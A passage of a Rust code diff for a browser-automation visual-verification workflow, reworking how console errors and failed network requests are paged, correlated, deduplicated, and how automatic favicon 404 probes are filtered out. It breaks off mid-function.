+                    .query_map(rusqlite::params![wf.workflow_id, subject_id, keep], |r| {
+                        r.get::<_, String>(0)
+                    })?;
+                rows.collect::<rusqlite::Result<_>>()?
+            };
+            for id in ids {
+                crate::tasks::consume_bookmark(
+                    tx,
+                    &id,
+                    "superseded",
+                    &json!({"decision": "superseded"}),
+                    &now,
+                )?;
+                crate::tasks::cancel_task_for_bookmark(tx, &id, &now)?;
+            }
+            Ok(())
+        })
     }
 
     #[allow(clippy::too_many_arguments)]
@@ -1984,13 +4727,13 @@ impl Workflows {
             }
         }
 
-        let mut seen_console_errors = 0usize;
-        let mut console_errors = collect_console_errors(
+        let mut console_cursor = ConsoleErrorCursor::default();
+        let _ = collect_console_errors(
             broker,
             &thread_id,
             &session.session_id,
             "initial",
-            &mut seen_console_errors,
+            &mut console_cursor,
             &mut findings,
         );
 
@@ -2057,10 +4800,18 @@ impl Workflows {
                                     msg,
                                 ))
                             } else {
-                                seen_console_errors = 0;
+                                console_cursor.reset_for_navigation();
                                 broker
                                     .navigate(&thread_id, &session.session_id, &nav_url)
-                                    .map(|_| ())
+                                    .map(|doc| {
+                                        if let Some(new_loader) = doc["loader_id"]
+                                            .as_str()
+                                            .map(str::trim)
+                                            .filter(|s| !s.is_empty())
+                                        {
+                                            console_cursor.retain_probes_for_loader(new_loader);
+                                        }
+                                    })
                             }
                         }
                     }
@@ -2176,15 +4927,22 @@ impl Workflows {
                     );
                 }
             }
-            console_errors += collect_console_errors(
+            let _ = collect_console_errors(
                 broker,
                 &thread_id,
                 &session.session_id,
                 &state_name,
-                &mut seen_console_errors,
+                &mut console_cursor,
                 &mut findings,
             );
         }
+
+        deduplicate_findings(&mut findings);
+
+        let console_errors = findings
+            .iter()
+            .filter(|f| f.check == "console_errors" && f.severity == "blocking")
+            .count();
 
         let checks = VisualChecks {
             layout: CheckStatus {
@@ -2250,7 +5008,8 @@ impl Workflows {
             accepted_by: None,
             accepted_reason: None,
             acceptances: Vec::new(),
-            role: VISUAL_VERIFY_ROLE.to_owned(),
+            executor: VISUAL_VERIFY_EXECUTOR.to_owned(),
+            role: None,
             backend: session.backend.as_str().to_owned(),
             headless: session.capabilities.headless && session.backend.is_headless(),
             url: Some(strip_url_credentials(target_url)),
@@ -2291,7 +5050,7 @@ pub(crate) fn emit_visual_verify_event(
         "project_id": wf.project_id,
         "issue_id": wf.issue_id,
         "stage_id": stage_id,
-        "role": result.role,
+        "executor": result.executor,
         "status": result.event_status(),
         "summary": result.summary,
         "passed": result.passed,
@@ -2310,6 +5069,9 @@ pub(crate) fn emit_visual_verify_event(
         "governed_actions": result.governed_actions,
         "design_check_count": result.design_checks.len(),
     });
+    if let Some(role) = result.role.as_deref().filter(|s| !s.is_empty()) {
+        payload["role"] = Value::String(role.to_owned());
+    }
     if let Some(reason) = &result.skip_reason {
         payload["skip_reason"] = Value::String(reason.clone());
     }
@@ -2341,7 +5103,8 @@ fn failed_setup_result(workflow_id: &str, reason: &str) -> VisualVerifyResult {
         accepted_by: None,
         accepted_reason: None,
         acceptances: Vec::new(),
-        role: VISUAL_VERIFY_ROLE.to_owned(),
+        executor: VISUAL_VERIFY_EXECUTOR.to_owned(),
+        role: None,
         backend: BackendKind::HeadlessChromium.as_str().to_owned(),
         headless: true,
         url: None,
@@ -2362,23 +5125,80 @@ fn failed_setup_result(workflow_id: &str, reason: &str) -> VisualVerifyResult {
     }
 }
 
+fn next_finding_id(out: &[VisualFinding], next_seq: &mut usize) -> String {
+    let max_existing = out
+        .iter()
+        .filter_map(|f| f.id.strip_prefix("vf-")?.parse::<usize>().ok())
+        .max()
+        .unwrap_or(0);
+    let id_num = (*next_seq).max(max_existing).saturating_add(1);
+    *next_seq = id_num;
+    format!("vf-{id_num}")
+}
+
 fn push_finding(out: &mut Vec<VisualFinding>, check: &str, severity: &str, message: String) {
+    let mut seq = 0;
+    let _ = push_finding_with_seq(out, &mut seq, check, severity, message, &[]);
+}
+
+fn push_finding_with_seq(
+    out: &mut Vec<VisualFinding>,
+    next_seq: &mut usize,
+    check: &str,
+    severity: &str,
+    message: String,
+    pending_ids: &[&str],
+) -> Option<(String, String)> {
     if out.len() >= MAX_FINDINGS {
-        return;
+        return None;
     }
     let clean = scrub_text(&message);
-    if !out.iter().any(|f| f.check == check && f.message == clean) {
-        let id = format!("vf-{}", out.len() + 1);
-        out.push(VisualFinding {
-            id,
-            check: check.to_owned(),
-            severity: severity.to_owned(),
-            message: clean,
-            accepted: false,
-            accepted_by: None,
-            accepted_reason: None,
-        });
+    if let Some(existing) = out
+        .iter()
+        .find(|f| f.check == check && f.message == clean && !pending_ids.contains(&f.id.as_str()))
+    {
+        return Some((existing.id.clone(), existing.message.clone()));
     }
+    let id = next_finding_id(out, next_seq);
+    out.push(VisualFinding {
+        id: id.clone(),
+        check: check.to_owned(),
+        severity: severity.to_owned(),
+        message: clean.clone(),
+        accepted: false,
+        accepted_by: None,
+        accepted_reason: None,
+    });
+    Some((id, clean))
+}
+
+fn push_pending_finding_with_seq(
+    out: &mut Vec<VisualFinding>,
+    next_seq: &mut usize,
+    check: &str,
+    severity: &str,
+    message: String,
+) -> Option<(String, String)> {
+    if out.len() >= MAX_FINDINGS {
+        return None;
+    }
+    let clean = scrub_text(&message);
+    let id = next_finding_id(out, next_seq);
+    out.push(VisualFinding {
+        id: id.clone(),
+        check: check.to_owned(),
+        severity: severity.to_owned(),
+        message: clean.clone(),
+        accepted: false,
+        accepted_by: None,
+        accepted_reason: None,
+    });
+    Some((id, clean))
+}
+
+fn deduplicate_findings(out: &mut Vec<VisualFinding>) {
+    let mut seen: std::collections::HashSet<(String, String)> = std::collections::HashSet::new();
+    out.retain(|f| seen.insert((f.check.clone(), f.message.clone())));
 }
 
 fn collect_audit_findings(audit: &PageVisualAudit, state: &str, out: &mut Vec<VisualFinding>) {
@@ -2432,41 +5252,1023 @@ fn collect_audit_findings(audit: &PageVisualAudit, state: &str, out: &mut Vec<Vi
     }
 }
 
+struct KnownNetworkRequest {
+    method: String,
+    url: String,
+    status: u16,
+    status_text: Option<String>,
+    resource_type: String,
+    initiator_type: Option<String>,
+    loader_id: Option<String>,
+}
+
+struct PendingConsole404 {
+    finding_id: String,
+    pending_message: String,
+    state: String,
+    text: String,
+    request_id: Option<String>,
+    entry_url: Option<String>,
+}
+
+struct SuppressedFaviconProbe {
+    state: String,
+    method: String,
+    url: String,
+    loader_id: Option<String>,
+    console_text: String,
+}
+
+const MAX_SUPPRESSED_FAVICON_PROBES: usize = 32;
+
+#[derive(Default)]
+struct ConsoleErrorCursor {
+    seen_console: usize,
+    seen_failed_network: usize,
+    /// Set when a previous `broker.network` read failed so the next successful read resyncs the
+    /// cursor without attributing stale failed responses from an earlier state to URL-less errors.
+    network_unsynced: bool,
+    /// Monotonic counter so finding IDs (`vf-N`) remain unique even after a reconciled favicon
+    /// finding is removed from the list.
+    next_finding_seq: usize,
+    /// Failed network responses indexed by `request_id` (including browser-initiated GET
+    /// `/favicon.ico` 404 probes), retained across collections so a console error carrying
+    /// `request_id` resolves accurately whether its network response arrived before, with, or
+    /// after the console entry.
+    known_requests: std::collections::HashMap<String, KnownNetworkRequest>,
+    /// Unresolved 404 findings kept distinct (never deduplicated until reconciled) so a late
+    /// favicon response can only remove its own finding and never erase a sibling missing-script
+    /// failure, and an explicit favicon-URL 404 waits for its request metadata before deciding.
+    pending_404s: Vec<PendingConsole404>,
+    /// Per-document (`loader_id`) union of absolute URLs (credentials and fragment stripped)
+    /// declared by `<link rel~="icon">` elements observed at icon response arrival or collection
+    /// time. A `/favicon.ico` 404 matching any declared icon for that document — or arriving from
+    /// a document that is no longer current — is a real broken asset and is never ignored.
+    declared_icons_by_loader:
+        std::collections::HashMap<Option<String>, std::collections::HashSet<String>>,
+    /// Automatic `/favicon.ico` 404 probes suppressed in earlier collections on the current
+    /// document, retained for same-loader revalidation so a later interaction (e.g. a button
+    /// click) that explicitly declares `<link rel="icon" href="/favicon.ico">` without Chrome
+    /// retrying the cached 404 still blocks.
+    suppressed_favicon_probes: Vec<SuppressedFaviconProbe>,
+}
+
+impl ConsoleErrorCursor {
+    /// Resets per-buffer console/network cursors across `broker.navigate`, while preserving
+    /// `suppressed_favicon_probes` (and `declared_icons_by_loader`) until a confirmed loader
+    /// change occurs so same-document `#fragment` navigations never lose retained probes.
+    fn reset_for_navigation(&mut self) {
+        self.seen_console = 0;
+        self.seen_failed_network = 0;
+        self.network_unsynced = false;
+        self.known_requests.clear();
+        self.pending_404s.clear();
+    }
+
+    fn retain_probes_for_loader(&mut self, loader_id: &str) {
+        self.suppressed_favicon_probes
+            .retain(|p| p.loader_id.as_deref() == Some(loader_id));
+    }
+
+    fn record_suppressed_favicon_probe(
+        &mut self,
+        state: &str,
+        method: &str,
+        url: &str,
+        loader_id: Option<&str>,
+        console_text: &str,
+    ) {
+        let already_recorded = self.suppressed_favicon_probes.iter().any(|p| {
+            p.loader_id.as_deref() == loader_id && p.url == url && p.console_text == console_text
+        });
+        if already_recorded {
+            return;
+        }
+        if self.suppressed_favicon_probes.len() >= MAX_SUPPRESSED_FAVICON_PROBES {
+            self.suppressed_favicon_probes.remove(0);
+        }
+        self.suppressed_favicon_probes.push(SuppressedFaviconProbe {
+            state: state.to_owned(),
+            method: method.to_owned(),
+            url: url.to_owned(),
+            loader_id: loader_id.map(str::to_owned),
+            console_text: console_text.to_owned(),
+        });
+    }
+}
+
+struct FailedNetworkEntry {
+    method: String,
+    url: String,
+    status: u16,
+    request_id: Option<String>,
+    used: bool,
+}
+
+fn extract_inline_urls(text: &str) -> Vec<String> {
+    let mut urls = Vec::new();
+    let mut offset = 0;
+    while offset < text.len() {
+        let rest = &text[offset..];
+        let Some(rel_start) = (match (rest.find("http://"), rest.find("https://")) {
+            (Some(a), Some(b)) => Some(a.min(b)),
+            (Some(a), None) => Some(a),
+            (None, Some(b)) => Some(b),
+            (None, None) => None,
+        }) else {
+            break;
+        };
+        let abs_start = offset + rel_start;
+        let tail = &text[abs_start..];
+        let end = tail
+            .find(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | '<' | '>' | '`'))
+            .unwrap_or(tail.len());
+        // Only treat `http(s)://` as a standalone inline URL when preceded by whitespace or an
+        // opening delimiter — never when embedded inside a query parameter such as
+        // `GET /api?next=https://example.org/favicon.ico`.
+        let preceded_by_boundary = text[..abs_start].chars().next_back().is_none_or(|c| {
+            c.is_whitespace() || matches!(c, '"' | '\'' | '(' | '[' | '{' | '<' | '`')
+        });
+        if preceded_by_boundary {
+            let raw = tail[..end].trim_end_matches([')', ']', '}', ',', '.', ';', ':']);
+            if !raw.is_empty() {
+                urls.push(strip_url_credentials(raw));
+            }
+        }
+        offset = abs_start + end.max(1);
+    }
+    urls
+}
+
+fn is_network_console_message(text: &str) -> bool {
+    let lower = text.to_ascii_lowercase();
+    [
+        "failed to load resource",
+        "status of ",
+        "server responded",
+        "http error",
+        "network error",
+        "net::err_",
+        "fetch",
+        "xhr",
+        "cors",
+    ]
+    .iter()
+    .any(|needle| lower.contains(needle))
+}
+
 fn collect_console_errors(
     broker: &BrowserBroker,
     thread_id: &str,
     session_id: &str,
     state: &str,
-    seen: &mut usize,
+    cursor: &mut ConsoleErrorCursor,
     out: &mut Vec<VisualFinding>,
 ) -> usize {
-    let entries = broker
-        .console(
-            thread_id,
-            session_id,
-            tamma_computer_use::browser::broker::ConsoleFilter {
-                level: Some("error".to_owned()),
-                contains: None,
-                limit: Some(50),
-            },
-        )
-        .ok()
-        .and_then(|v| v["entries"].as_array().cloned())
-        .unwrap_or_default();
-    let start = (*seen).min(entries.len());
-    let new_entries = &entries[start..];
-    *seen = entries.len();
-    for e in new_entries {
-        if let Some(text) = e["text"].as_str() {
-            push_finding(
-                out,
-                "console_errors",
-                "blocking",
-                format!("[{state}] console error: {text}"),
+    const PAGE_LIMIT: usize = 100;
+    const MAX_PAGES: usize = 20;
+
+    let read_console_pages = |cursor: &mut ConsoleErrorCursor, entries: &mut Vec<Value>| {
+        for _ in 0..MAX_PAGES {
+            let Ok(page_val) = broker.console(
+                thread_id,
+                session_id,
+                tamma_computer_use::browser::broker::ConsoleFilter {
+                    level: Some("error".to_owned()),
+                    contains: None,
+                    offset: Some(cursor.seen_console),
+                    limit: Some(PAGE_LIMIT),
+                },
+            ) else {
+                break;
+            };
+            let Some(page) = page_val["entries"].as_array() else {
+                break;
+            };
+            let count = page.len();
+            cursor.seen_console = cursor.seen_console.saturating_add(count);
+            entries.extend(page.iter().cloned());
+            if count < PAGE_LIMIT {
+                break;
+            }
+        }
+    };
+
+    let read_network_pages = |cursor: &mut ConsoleErrorCursor,
+                              raw_network: &mut Vec<Value>,
+                              network_read_failed: &mut bool,
+                              reached_network_end: &mut bool| {
+        *reached_network_end = false;
+        for _ in 0..MAX_PAGES {
+            let Ok(page_val) = broker.network(
+                thread_id,
+                session_id,
+                tamma_computer_use::browser::broker::NetworkFilter {
+                    url_contains: None,
+                    min_status: Some(400),
+                    resource_type: None,
+                    offset: Some(cursor.seen_failed_network),
+                    limit: Some(PAGE_LIMIT),
+                },
+            ) else {
+                *network_read_failed = true;
+                break;
+            };
+            let Some(page) = page_val["entries"].as_array() else {
+                *network_read_failed = true;
+                break;
+            };
+            let count = page.len();
+            cursor.seen_failed_network = cursor.seen_failed_network.saturating_add(count);
+            raw_network.extend(page.iter().cloned());
+            if count < PAGE_LIMIT {
+                *reached_network_end = true;
+                break;
+            }
+        }
+    };
+
+    let mut new_entries: Vec<Value> = Vec::new();
+    read_console_pages(cursor, &mut new_entries);
+
+    let was_network_unsynced = cursor.network_unsynced;
+    let mut raw_network: Vec<Value> = Vec::new();
+    let mut network_read_failed = false;
+    let mut reached_network_end = false;
+    read_network_pages(
+        cursor,
+        &mut raw_network,
+        &mut network_read_failed,
+        &mut reached_network_end,
+    );
+
+    // If `broker.network()` observed failed HTTP responses (e.g. a 404) whose `request_id` was
+    // not yet present in the earlier `broker.console()` read, drain console errors once more so a
+    // `Log.entryAdded` arriving right after `Network.responseReceived` is captured in this pass.
+    let has_unmatched_failed_net = raw_network.iter().any(|n| {
+        let Some(status) = n["status"].as_u64() else {
+            return false;
+        };
+        if status < 400 {
+            return false;
+        }
+        match n["request_id"]
+            .as_str()
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+        {
+            Some(rid) => !new_entries
+                .iter()
+                .any(|e| e["request_id"].as_str().map(str::trim) == Some(rid)),
+            None => new_entries.is_empty(),
+        }
+    });
+    if has_unmatched_failed_net {
+        let before_second_console = new_entries.len();
+        read_console_pages(cursor, &mut new_entries);
+        // If that second console read picked up newly arrived entries (e.g. Chrome's automatic
+        // `/favicon.ico` 404 arriving during the second read) whose `request_id` is not yet in
+        // `raw_network` or `cursor.known_requests`, run one final bounded network read before
+        // deciding so a clean page is never falsely blocked by an unread network entry.
+        let needs_final_network = new_entries[before_second_console..].iter().any(|e| {
+            match e["request_id"]
+                .as_str()
+                .map(str::trim)
+                .filter(|s| !s.is_empty())
+            {
+                Some(rid) => {
+                    !cursor.known_requests.contains_key(rid)
+                        && !raw_network
+                            .iter()
+                            .any(|n| n["request_id"].as_str().map(str::trim) == Some(rid))
+                }
+                None => e["text"].as_str().is_some_and(is_network_console_message),
+            }
+        });
+        if needs_final_network && !network_read_failed && reached_network_end {
+            read_network_pages(
+                cursor,
+                &mut raw_network,
+                &mut network_read_failed,
+                &mut reached_network_end,
             );
         }
     }
-    new_entries.len()
+
+    if network_read_failed || !reached_network_end {
+        cursor.network_unsynced = true;
+        cursor.pending_404s.retain(|u| u.request_id.is_some());
+    } else if was_network_unsynced {
+        cursor.network_unsynced = false;
+        cursor.pending_404s.retain(|u| u.request_id.is_some());
+    }
+
+    struct RawParsedNetwork {
+        method: String,
+        raw_url: String,
+        clean_url: String,
+        status: u16,
+        resource_type: String,
+        initiator_type: Option<String>,
+        request_id: Option<String>,
+        loader_id: Option<String>,
+    }
+
+    let raw_parsed_network: Vec<RawParsedNetwork> = raw_network
+        .iter()
+        .filter_map(|n| {
+            let raw_url = n["url"].as_str()?.trim();
+            if raw_url.is_empty() {
+                return None;
+            }
+            let status = n["status"].as_u64()? as u16;
+            if status < 400 {
+                return None;
+            }
+            let status_text = n
+                .get("status_text")
+                .and_then(Value::as_str)
+                .map(str::to_owned);
+            let method = n["method"].as_str().unwrap_or("GET").to_owned();
+            let resource_type = n["resource_type"].as_str().unwrap_or("other").to_owned();
+            let initiator_type = n["initiator_type"]
+                .as_str()
+                .map(str::trim)
+                .filter(|t| !t.is_empty())
+                .map(str::to_owned);
+            let loader_id = n["loader_id"]
+                .as_str()
+                .map(str::trim)
+                .filter(|id| !id.is_empty())
+                .map(str::to_owned);
+            let clean_url = strip_url_credentials(raw_url);
+            let request_id = n["request_id"]
+                .as_str()
+                .map(str::trim)
+                .filter(|id| !id.is_empty())
+                .map(str::to_owned);
+            // Retain exact request identity across collections (including browser-initiated
+            // GET /favicon.ico 404 probes) so console errors carrying `request_id` resolve in
+            // any collection order.
+            if let Some(ref req_id) = request_id {
+                cursor.known_requests.insert(
+                    req_id.clone(),
+                    KnownNetworkRequest {
+                        method: method.clone(),
+                        url: clean_url.clone(),
+                        status,
+                        status_text,
+                        resource_type: resource_type.clone(),
+                        initiator_type: initiator_type.clone(),
+                        loader_id: loader_id.clone(),
+                    },
+                );
+            }
+            Some(RawParsedNetwork {
+                method,
+                raw_url: raw_url.to_owned(),
+                clean_url,
+                status,
+                resource_type,
+                initiator_type,
+                request_id,
+                loader_id,
+            })
+        })
+        .collect();
+
+    // Prune previously suppressed probes whenever the tab has moved to a different document
+    // loader (including click-driven link/button/script navigations, not only explicit
+    // `broker.navigate` interactions) before deciding whether to inspect declared icons.
+    if !cursor.suppressed_favicon_probes.is_empty() {
+        if let Ok(Some(live_loader)) = broker.current_loader_id(thread_id, session_id) {
+            cursor.retain_probes_for_loader(&live_loader);
+        }
+    }
+
+    let is_probe_net = |method: &str, url: &str, status: u16, rtype: &str, init: Option<&str>| {
+        tamma_computer_use::browser::backend::is_browser_favicon_probe_network(
+            method, url, status, rtype, init,
+        )
+    };
+    let has_favicon_candidate = raw_parsed_network.iter().any(|n| {
+        is_probe_net(
+            &n.method,
+            &n.raw_url,
+            n.status,
+            &n.resource_type,
+            n.initiator_type.as_deref(),
+        )
+    }) || new_entries.iter().any(|e| {
+        e["request_id"]
+            .as_str()
+            .map(str::trim)
+            .filter(|id| !id.is_empty())
+            .and_then(|id| cursor.known_requests.get(id))
+            .is_some_and(|r| {
+                is_probe_net(
+                    &r.method,
+                    &r.url,
+                    r.status,
+                    &r.resource_type,
+                    r.initiator_type.as_deref(),
+                )
+            })
+    }) || cursor.pending_404s.iter().any(|p| {
+        p.request_id
+            .as_deref()
+            .and_then(|id| cursor.known_requests.get(id))
+            .is_some_and(|r| {
+                is_probe_net(
+                    &r.method,
+                    &r.url,
+                    r.status,
+                    &r.resource_type,
+                    r.initiator_type.as_deref(),
+                )
+            })
+    }) || !cursor.suppressed_favicon_probes.is_empty();
+
+    // Only pay for the DOM icon declaration read when there is an actual candidate `/favicon.ico`
+    // 404 probe in this collection (avoiding per-collection DOM eval overhead on clean pages).
+    let (declared_icons_checked, current_loader_id) = if has_favicon_candidate {
+        match broker.declared_icon_urls(thread_id, session_id) {
+            Ok(snap) => {
+                cursor
+                    .declared_icons_by_loader
+                    .entry(snap.loader_id.clone())
+                    .or_default()
+                    .extend(snap.urls);
+                (true, snap.loader_id)
+            }
+            Err(_) => (false, None),
+        }
+    } else {
+        (false, None)
+    };
+    let is_declared_or_stale_doc = |url: &str, req_loader_id: Option<&str>| -> bool {
+        if !declared_icons_checked {
+            return true;
+        }
+        // Tie each icon 404 to the document (`loader_id`) that requested it: if that document
+        // is no longer current at collection (e.g. navigated away), fail closed and block.
+        if req_loader_id != current_loader_id.as_deref() {
+            return true;
+        }
+        let key = req_loader_id.map(str::to_owned);
+        cursor
+            .declared_icons_by_loader
+            .get(&key)
+            .is_some_and(|urls| urls.contains(url))
+    };
+
+    let mut blocking_added = 0usize;
+    // Revalidate previously suppressed automatic `/favicon.ico` 404 probes on the same document
+    // loader: if a later interaction (e.g. click) declared `<link rel="icon" href="/favicon.ico">`
+    // — or declared-icon inspection now fails — promote the suppressed probe to a blocking error
+    // even though Chrome does not retry the cached 404.
+    if !cursor.suppressed_favicon_probes.is_empty() {
+        let mut still_suppressed = Vec::with_capacity(cursor.suppressed_favicon_probes.len());
+        let pending_ids: Vec<String> = cursor
+            .pending_404s
+            .iter()
+            .map(|p| p.finding_id.clone())
+            .collect();
+        let pending_id_refs: Vec<&str> = pending_ids.iter().map(String::as_str).collect();
+        for probe in cursor.suppressed_favicon_probes.drain(..) {
+            if !declared_icons_checked {
+                let message = if probe.console_text.contains(&probe.url) {
+                    format!("[{}] console error: {}", probe.state, probe.console_text)
+                } else {
+                    format!(
+                        "[{}] console error: {} — {} {}",
+                        probe.state, probe.console_text, probe.method, probe.url
+                    )
+                };
+                let _ = push_finding_with_seq(
+                    out,
+                    &mut cursor.next_finding_seq,
+                    "console_errors",
+                    "blocking",
+                    message,
+                    &pending_id_refs,
+                );
+                blocking_added += 1;
+            } else if probe.loader_id != current_loader_id {
+                // Document navigated away after the earlier loader was verified clean; drop probe.
+            } else if cursor
+                .declared_icons_by_loader
+                .get(&probe.loader_id)
+                .is_some_and(|urls| urls.contains(&probe.url))
+            {
+                let message = if probe.console_text.contains(&probe.url) {
+                    format!("[{}] console error: {}", probe.state, probe.console_text)
+                } else {
+                    format!(
+                        "[{}] console error: {} — {} {}",
+                        probe.state, probe.console_text, probe.method, probe.url
+                    )
+                };
+                let _ = push_finding_with_seq(
+                    out,
+                    &mut cursor.next_finding_seq,
+                    "console_errors",
+                    "blocking",
+                    message,
+                    &pending_id_refs,
+                );
+                blocking_added += 1;
+            } else {
+                still_suppressed.push(probe);
+            }
+        }
+        cursor.suppressed_favicon_probes = still_suppressed;
+    }
+
+    let mut failed_network: Vec<FailedNetworkEntry> = raw_parsed_network
+        .into_iter()
+        .filter_map(|n| {
+            // Exclude ONLY positively identified browser-initiated automatic GET /favicon.ico
+            // 404 probes (exact lowercase path, no query, resource_type=other, initiator=other,
+            // from the current document, AND not declared by `<link rel~="icon">`) from the
+            // status-only correlation pool so they never attach to an unrelated URL-less error.
+            // Declared icons, stale-document icons, app fetches, `/FAVICON.ICO`, POSTs, and 500s
+            // stay real failures.
+            if !is_declared_or_stale_doc(&n.clean_url, n.loader_id.as_deref())
+                && is_probe_net(
+                    &n.method,
+                    &n.raw_url,
+                    n.status,
+                    &n.resource_type,
+                    n.initiator_type.as_deref(),
+                )
+            {
+                return None;
+            }
+            Some(FailedNetworkEntry {
+                method: n.method,
+                url: n.clean_url,
+                status: n.status,
+                request_id: n.request_id,
+                used: false,
+            })
+        })
+        .collect();
+
+    struct ParsedConsoleError<'a> {
+        text: &'a str,
+        entry_url: Option<String>,
+        request_id: Option<String>,
+        known_method: Option<String>,
+        known_status: Option<u16>,
+        inline_urls: Vec<String>,
+        status_hint: Option<u16>,
+    }
+
+    let mut newly_suppressed_probes: Vec<(String, String, String, Option<String>, String)> =
+        Vec::new();
+    let parsed: Vec<ParsedConsoleError<'_>> = new_entries
+        .iter()
+        .filter_map(|e| {
+            let text = e["text"].as_str()?;
+            let entry_url = e["url"]
+                .as_str()
+                .map(str::trim)
+                .filter(|u| !u.is_empty())
+                .map(strip_url_credentials);
+            let request_id = e["request_id"]
+                .as_str()
+                .map(str::trim)
+                .filter(|id| !id.is_empty())
+                .map(str::to_owned);
+            let inline_urls = extract_inline_urls(text);
+            let status_hint = tamma_computer_use::browser::backend::extract_http_error_status(text);
+
+            // Resolve request metadata ONLY via exact `request_id` (never by URL-only lookup
+            // against older responses). Drop ONLY when full probe metadata confirms this is the
+            // browser's own automatic GET /favicon.ico 404 probe AND the whole console message
+            // matches a known harmless format verbatim.
+            let known_req = request_id
+                .as_deref()
+                .and_then(|id| cursor.known_requests.get(id));
+            let probe = known_req.map(|r| tamma_computer_use::browser::backend::FaviconProbeMeta {
+                method: r.method.as_str(),
+                url: r.url.as_str(),
+                status: r.status,
+                status_text: r.status_text.as_deref(),
+                resource_type: r.resource_type.as_str(),
+                initiator_type: r.initiator_type.as_deref(),
+            });
+            if let Some(r) = known_req {
+                if !is_declared_or_stale_doc(&r.url, r.loader_id.as_deref())
+                    && tamma_computer_use::browser::backend::is_sole_favicon_get_404_message(
+                        text, probe,
+                    )
+                {
+                    newly_suppressed_probes.push((
+                        state.to_owned(),
+                        r.method.clone(),
+                        r.url.clone(),
+                        r.loader_id.clone(),
+                        text.to_owned(),
+                    ));
+                    return None;
+                }
+            }
+
+            let effective_url = entry_url
+                .clone()
+                .or_else(|| known_req.map(|r| r.url.clone()));
+            let known_method = known_req.map(|r| r.method.clone());
+            let known_status = known_req.map(|r| r.status);
+
+            Some(ParsedConsoleError {
+                text,
+                entry_url: effective_url,
+                request_id,
+                known_method,
+                known_status,
+                inline_urls,
+                status_hint,
+            })
+        })
+        .collect();
+
+    let mut matched_net: Vec<Option<usize>> = vec![None; parsed.len()];
+
+    // Pass 1: reserve exact `request_id` matches first, then explicit URL and inline URL matches,
+    // so URL-less errors cannot steal them.
+    for (idx, item) in parsed.iter().enumerate() {
+        let mut reserved_entry_url = None;
+        if let Some(req_id) = item.request_id.as_deref() {
+            if let Some(net_idx) = failed_network
+                .iter()
+                .position(|n| !n.used && n.request_id.as_deref() == Some(req_id))
+            {
+                failed_network[net_idx].used = true;
+                matched_net[idx] = Some(net_idx);
+                reserved_entry_url = item.entry_url.as_deref();
+            }
+        }
+        if matched_net[idx].is_none() {
+            if let Some(clean_url) = item.entry_url.as_deref() {
+                let req_compatible = |n: &FailedNetworkEntry| {
+                    item.request_id.is_none()
+                        || n.request_id.is_none()
+                        || n.request_id == item.request_id
+                };
+                let found = failed_network
+                    .iter()
+                    .position(|n| {
+                        !n.used
+                            && req_compatible(n)
+                            && n.url == clean_url
+                            && item.status_hint.is_none_or(|code| n.status == code)
+                    })
+                    .or_else(|| {
+                        failed_network
+                            .iter()
+                            .position(|n| !n.used && req_compatible(n) && n.url == clean_url)
+                    });
+                if let Some(net_idx) = found {
+                    failed_network[net_idx].used = true;
+                    matched_net[idx] = Some(net_idx);
+                    reserved_entry_url = Some(clean_url);
+                }
+            }
+        }
+        // Reserve inline URLs embedded in the console message independently of `entry_url`
+        // (Chromium attaches the calling script URL such as `app.js` to console calls whose
+        // text names a failed resource such as `known.js`).
+        for inline_url in &item.inline_urls {
+            if reserved_entry_url.is_some_and(|u| u == inline_url) {
+                continue;
+            }
+            let found = failed_network
+                .iter()
+                .position(|n| {
+                    !n.used
+                        && n.url == *inline_url
+                        && item.status_hint.is_none_or(|code| n.status == code)
+                })
+                .or_else(|| {
+                    failed_network
+                        .iter()
+                        .position(|n| !n.used && n.url == *inline_url)
+                });
+            if let Some(net_idx) = found {
+                failed_network[net_idx].used = true;
+            }
+        }
+    }
+
+    // Passes 2 & 3: correlate remaining URL-less network errors (without `request_id`) against
+    // unreserved failed responses ONLY while the network cursor is in sync with the console cursor.
+    if !was_network_unsynced && !network_read_failed && reached_network_end {
+        // Pass 2: reserve status-specific URL-less matches (e.g. 404) before generic fallback.
+        for (idx, item) in parsed.iter().enumerate() {
+            let Some(code) = item.status_hint else {
+                continue;
+            };
+            if item.entry_url.is_some()
+                || item.request_id.is_some()
+                || !item.inline_urls.is_empty()
+                || !is_network_console_message(item.text)
+            {
+                continue;
+            }
+            if let Some(net_idx) = failed_network
+                .iter()
+                .position(|n| !n.used && n.status == code)
+            {
+                failed_network[net_idx].used = true;
+                matched_net[idx] = Some(net_idx);
+            }
+        }
+
+        // Pass 3: correlate remaining generic URL-less network errors (without a status code).
+        for (idx, item) in parsed.iter().enumerate() {
+            if item.status_hint.is_some()
+                || item.entry_url.is_some()
+                || item.request_id.is_some()
+                || !item.inline_urls.is_empty()
+                || !is_network_console_message(item.text)
+            {
+                continue;
+            }
+            if let Some(net_idx) = failed_network.iter().position(|n| !n.used) {
+                failed_network[net_idx].used = true;
+                matched_net[idx] = Some(net_idx);
+            }
+        }
+    }
+
+    let network_in_sync = !was_network_unsynced && !network_read_failed && reached_network_end;
+
+    // Reconcile previously recorded pending 404s against newly arrived network responses.
+    // Pass A: exact `request_id` matches first (runs even when `network_unsynced`), so a
+    // request-identified pending entry claims its exact network entry before status-only fallback.
+    if !cursor.pending_404s.is_empty() {
+        let mut after_req_id = Vec::with_capacity(cursor.pending_404s.len());
+        for pending in cursor.pending_404s.drain(..) {
+            if let Some(ref req_id) = pending.request_id {
+                if let Some(net) = cursor.known_requests.get(req_id) {
+                    if let Some(net_idx) = failed_network
+                        .iter()
+                        .position(|n| !n.used && n.request_id.as_deref() == Some(req_id.as_str()))
+                    {
+                        failed_network[net_idx].used = true;
+                    }
+                    let probe = Some(tamma_computer_use::browser::backend::FaviconProbeMeta {
+                        method: net.method.as_str(),
+                        url: net.url.as_str(),
+                        status: net.status,
+                        status_text: net.status_text.as_deref(),
+                        resource_type: net.resource_type.as_str(),
+                        initiator_type: net.initiator_type.as_deref(),
+                    });
+                    if !is_declared_or_stale_doc(&net.url, net.loader_id.as_deref())
+                        && tamma_computer_use::browser::backend::is_sole_favicon_get_404_message(
+                            &pending.text,
+                            probe,
+                        )
+                    {
+                        out.retain(|f| {
+                            !(f.id == pending.finding_id && f.message == pending.pending_message)
+                        });
+                        newly_suppressed_probes.push((
+                            pending.state.clone(),
+                            net.method.clone(),
+                            net.url.clone(),
+                            net.loader_id.clone(),
+                            pending.text.clone(),
+                        ));
+                    } else {
+                        let resolved_msg = scrub_text(&if net.status == 404 {
+                            format!(
+                                "[{}] console error: {} — {} {}",
